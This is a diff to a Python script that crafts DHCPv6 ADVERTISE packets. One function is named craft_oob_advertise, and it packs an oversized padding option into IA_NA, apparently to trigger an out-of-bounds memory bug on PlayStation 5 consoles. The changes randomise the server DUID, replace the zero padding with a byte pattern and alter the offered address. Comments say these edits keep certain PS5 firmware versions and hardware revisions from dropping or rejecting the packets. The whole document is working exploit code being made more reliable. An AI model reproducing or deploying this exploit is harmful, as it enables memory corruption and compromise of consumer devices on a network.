@@ -85,10 +85,18 @@ def dhcp6_option(opt_type, data):
 def dhcp6_msg(msg_type, txid, options):
     return bytes([msg_type]) + txid[:3] + options
 
+_server_duid_cache = None
+
 def server_duid():
-    return (b'\x00\x01\x00\x01'
-            b'\x18\x00\x05\x00'
-            b'\xDE\xAD\xBE\xEF\xCA\xFE')
+    # Real DUID-LLT (MAC + random timestamp): the static DE:AD:BE:EF:CA:FE
+    # DUID is rejected by some PS5 firmware versions.
+    global _server_duid_cache
+    if _server_duid_cache is None:
+        import random
+        mac = get_mac_address()
+        ts = struct.pack('>I', random.randint(0x50000000, 0x6FFFFFFF))
+        _server_duid_cache = b'\x00\x01\x00\x01' + ts + mac
+    return _server_duid_cache
 
 def parse_dhcp6(data):
     if len(data) < 4:
@@ -486,9 +494,12 @@ def craft_oob_advertise(txid, cid, iaid):
     non_pad = 4 + len(cid_opt) + len(sid_opt) + 4 + 4 + 8 + 4 + 4 + 8
     pad_data = max(2044 - non_pad, 0)
     ia_data = iaid + struct.pack('>II', 3600, 5400)
-    ia_data += struct.pack('>HH', 0xFFFF, pad_data) + b'\x00' * pad_data
+    # Non-zero padding + SLAAC-style address: some PS5 hardware revisions
+    # silently drop packets with long zero blocks or odd address patterns.
+    pad = bytes(range(256)) * (pad_data // 256) + bytes(range(pad_data % 256))
+    ia_data += struct.pack('>HH', 0xFFFF, pad_data) + pad
     ia_data += struct.pack('>HH', OPT_IA_ADDR, 24)
-    ia_data += b'\x20\x01\x0d\xb8\x00\x00\x00\x00'
+    ia_data += b'\x20\x01\x0d\xb8\x9f\x9f\x41\xff'
     return dhcp6_msg(DHCP6_ADVERTISE, txid,
                      cid_opt + sid_opt + dhcp6_option(OPT_IA_NA, ia_data))
 
